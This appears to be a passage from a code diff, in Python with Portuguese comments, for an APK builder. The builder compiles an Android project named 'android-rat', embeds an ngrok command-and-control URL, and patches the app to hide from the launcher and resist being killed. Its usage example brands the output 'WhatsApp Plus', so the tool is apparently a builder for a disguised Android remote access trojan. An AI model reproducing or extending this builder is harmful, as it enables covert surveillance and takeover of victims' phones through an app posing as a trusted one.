+                    print(f"[COMPILE] [INFO] Log detalhado salvo em: {persistent_log.resolve()}")
+            except Exception as e_log:
+                print(f"[WARN] Erro ao salvar log persistente: {e_log}")
+            raise Exception(f"Erro ao compilar: {gradle_failure[:400] if gradle_failure else 'Erro desconhecido'}")
+        
+        apk_path = self.project_path / "app/build/outputs/apk/release/app-release.apk"
+        
+        if not apk_path.exists():
+            raise Exception("APK nao foi gerado")
+        
+        self._sign_apk_uber(apk_path)
+        
+        print("[OK] APK compilado com sucesso")
+        return apk_path
+    
+    def _sign_apk_uber(self, apk_path):
+        """Assina APK via sign_release_apk.ps1 (repo principal, nao diretorio isolado)."""
+        candidates = [
+            self.original_project_path.parent / "scripts" / "sign_release_apk.ps1",
+            self.original_project_path.parent.parent / "scripts" / "sign_release_apk.ps1",
+        ]
+        sign_script = next((p for p in candidates if p.exists()), None)
+        if not sign_script:
+            print("[SIGN] sign_release_apk.ps1 nao encontrado — APK so com assinatura Gradle")
+            return
+        
+        keystore = self.original_project_path / "google-services-release.jks"
+        env = os.environ.copy()
+        env["GANGSTAR REMOTE_APK_PATH"] = str(apk_path)
+        if sign_script.parent.parent.exists():
+            env["GANGSTAR REMOTE_PROJECT_ROOT"] = str(sign_script.parent.parent)
+        if keystore.exists():
+            env["GANGSTAR REMOTE_KEYSTORE"] = str(keystore)
+        
+        print(f"[SIGN] Uber APK Signer via {sign_script}")
+        result = subprocess.run(
+            ["powershell", "-ExecutionPolicy", "Bypass", "-File", str(sign_script)],
+            capture_output=True,
+            text=True,
+            env=env,
+        )
+        if result.stdout:
+            print(result.stdout.strip())
+        if result.returncode != 0:
+            err = (result.stderr or result.stdout or "")[-400:]
+            print(f"[WARN] Assinatura uber falhou (APK Gradle permanece): {err}")
+    
+    def build_visual_apk(self, app_name, icon_path, output_path, visual_config_json, hide_from_launcher=False, enable_anti_kill=True, language="pt"):
+        """
+        🎨 Gera APK Visual personalizado com telas customizadas (suporta builds paralelos)
+        """
+        cleanup_old_builds()
+        
+        print(f"[VISUAL-{self.build_id}] 🎨 Iniciando build do APK Visual: {app_name} (idioma: {language}, anti_kill: {enable_anti_kill})")
+        
+        try:
+            self.build_dir = BUILDS_DIR / f"visual_{self.build_id}"
+            self.build_dir.mkdir(parents=True, exist_ok=True)
+            
+            self._copy_project_isolated()
+            self._update_app_name(app_name)
+            self._update_app_language(language)
+            
+            if icon_path and os.path.exists(icon_path):
+                self._update_icon(icon_path)
+            
+            self._update_server_url(self.ngrok_url)
+            self._embed_visual_config(visual_config_json)
+            patch_hide_from_launcher(self.project_path, hide_from_launcher)
+            patch_anti_kill(self.project_path, enable_anti_kill)
+            
+            apk_path = self._compile_apk()
+            shutil.copy(apk_path, output_path)
+            
+            print(f"[VISUAL-{self.build_id}] [OK] APK Visual gerado: {output_path}")
+            return True
+            
+        except Exception as e:
+            print(f"[VISUAL-{self.build_id}] [ERRO] Erro: {e}")
+            import traceback
+            traceback.print_exc()
+            return False
+            
+        finally:
+            self._cleanup_build_dir()
+    
+    def _embed_visual_config(self, visual_config_json):
+        import json
+        
+        assets_dir = self.project_path / "app/src/main/assets"
+        assets_dir.mkdir(parents=True, exist_ok=True)
+        
+        config_path = assets_dir / "visual_config.json"
+        
+        with open(config_path, 'w', encoding='utf-8') as f:
+            if isinstance(visual_config_json, str):
+                f.write(visual_config_json)
+            else:
+                json.dump(visual_config_json, f, indent=2, ensure_ascii=False)
+        
+        print(f"[VISUAL] Configuração visual embedada")
+    
+    def _remove_visual_config(self):
+        try:
+            for cfg_name in ["visual_config.json", "studio_config.json"]:
+                cfg_path = self.project_path / f"app/src/main/assets/{cfg_name}"
+                if cfg_path.exists():
+                    cfg_path.unlink()
+                    print(f"[CLEANUP] Removido {cfg_name} do Modo Rápido")
+        except Exception as e:
+            print(f"[WARN] Erro ao remover visual/studio config: {e}")
+
+
+# ======================================================
+# EXEMPLO DE USO
+# ======================================================
+if __name__ == "__main__":
+    import gangstar_env
+
+    builder = APKBuilder(
+        android_project_path="C:/Users/Usuário/Downloads/PROJETO23/finalvnc/finalvnc/android-rat",
+        ngrok_url=gangstar_env.public_ws_url(),
+    )
+    
+    builder.build_custom_apk(
+        app_name="WhatsApp Plus",
+        icon_path="icon.png",
+        output_path="whatsapp-plus.apk"
+    )
